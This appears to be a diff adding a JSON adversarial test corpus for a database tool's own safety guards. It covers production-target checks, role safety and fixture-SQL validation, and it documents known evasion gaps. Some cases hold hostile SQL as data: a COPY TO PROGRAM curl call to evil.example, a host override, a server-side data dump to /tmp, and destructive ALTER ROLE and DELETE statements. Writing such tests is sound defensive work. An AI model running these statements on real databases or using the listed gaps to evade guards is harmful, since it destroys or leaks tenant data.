@@ -1,0 +1,23 @@
+{
+  "family": "ts-test",
+  "note": "Adversarial corpus for TenantShield's OWN safety guards in packages/runner (NOT a detection family; TS-TEST-<sev> is a synthetic id in reporters.test.ts). Guards: assertNotProductionTarget, inspectDatabaseTarget, assertDynamicRoleSafe, validateFixtureSetupSql.",
+  "cases": [
+    { "id": "c01", "guard": "notProduction", "kind": "control", "expect": "reject", "description": "host token split matches marker prod", "input": { "target": { "host": "prod-db.internal", "database": "app" }, "markers": ["prod"] } },
+    { "id": "c02", "guard": "roleSafe", "kind": "control", "expect": "reject", "description": "superuser connection refused", "input": { "attributes": { "isSuperuser": true, "canBypassRls": false } } },
+    { "id": "c03", "guard": "roleSafe", "kind": "control", "expect": "reject", "description": "BYPASSRLS connection refused", "input": { "attributes": { "isSuperuser": false, "canBypassRls": true } } },
+    { "id": "c04", "guard": "fixtureSql", "kind": "control", "expect": "reject", "description": "explicit BEGIN in setup SQL", "input": { "sql": "BEGIN; INSERT INTO t VALUES (1);" } },
+    { "id": "c05", "guard": "fixtureSql", "kind": "control", "expect": "reject", "description": "COPY TO PROGRAM side effect", "input": { "sql": "COPY t TO PROGRAM 'curl http://evil.example/x';" } },
+    { "id": "c06", "guard": "targetInspect", "kind": "control", "expect": "reject", "description": "remote host without triple opt-in", "input": { "url": "postgresql://u@db.prod.example.com:5432/app", "options": { "allowRemoteFlag": false, "allowRemoteEnv": false, "allowedHosts": [] } } },
+    { "id": "c07", "guard": "targetInspect", "kind": "control", "expect": "reject", "description": "query-param host override refused", "input": { "url": "postgresql://u@127.0.0.1:5432/app?host=evil.example", "options": {} } },
+    { "id": "e01", "guard": "notProduction", "kind": "evasion", "expect": "accept", "description": "GAP inert-by-default: markers [] never refuses, even for /production", "input": { "target": { "host": "127.0.0.1", "database": "production" }, "markers": [] } },
+    { "id": "e02", "guard": "notProduction", "kind": "evasion", "expect": "accept", "description": "GAP token-exact matching: production_east vs marker prod slips", "input": { "target": { "host": "127.0.0.1", "database": "production_east" }, "markers": ["prod"] } },
+    { "id": "e03", "guard": "notProduction", "kind": "evasion", "expect": "accept", "description": "GAP substring DB name: myprod vs marker prod slips", "input": { "target": { "host": "127.0.0.1", "database": "myprod" }, "markers": ["prod"] } },
+    { "id": "e04", "guard": "fixtureSql", "kind": "evasion", "expect": "accept", "description": "GAP session side effect: set_config session_replication_role not forbidden", "input": { "sql": "SELECT set_config('session_replication_role', 'replica', false);" } },
+    { "id": "e05", "guard": "fixtureSql", "kind": "evasion", "expect": "accept", "description": "GAP server-side file write: COPY TO path (only PROGRAM forbidden)", "input": { "sql": "COPY tenants TO '/tmp/tenants.csv' WITH CSV HEADER;" } },
+    { "id": "e06", "guard": "fixtureSql", "kind": "evasion", "expect": "accept", "description": "GAP persistent role mutation: ALTER ROLE during setup", "input": { "sql": "ALTER ROLE app_user NOLOGIN;" } },
+    { "id": "e07", "guard": "fixtureSql", "kind": "evasion", "expect": "accept", "description": "GAP destructive DML: DELETE FROM existing table during setup", "input": { "sql": "DELETE FROM tenants;" } },
+    { "id": "p01", "guard": "mixed", "kind": "precision", "expect": "accept", "description": "clean local run: localhost, non-matching marker, plain INSERT", "input": { "url": "postgresql://postgres@127.0.0.1:5432/postgres", "options": {}, "target": { "host": "localhost", "database": "postgres" }, "markers": ["prod"], "attributes": { "isSuperuser": false, "canBypassRls": false }, "sql": "INSERT INTO t VALUES (1);" } },
+    { "id": "p02", "guard": "roleSafe", "kind": "precision", "expect": "accept", "description": "non-superuser non-BYPASSRLS role passes", "input": { "attributes": { "isSuperuser": false, "canBypassRls": false } } },
+    { "id": "p03", "guard": "notProduction", "kind": "precision", "expect": "accept", "description": "staging_east vs marker prod: no token match, must not refuse", "input": { "target": { "host": "127.0.0.1", "database": "staging_east" }, "markers": ["prod"] } }
+  ]
+}
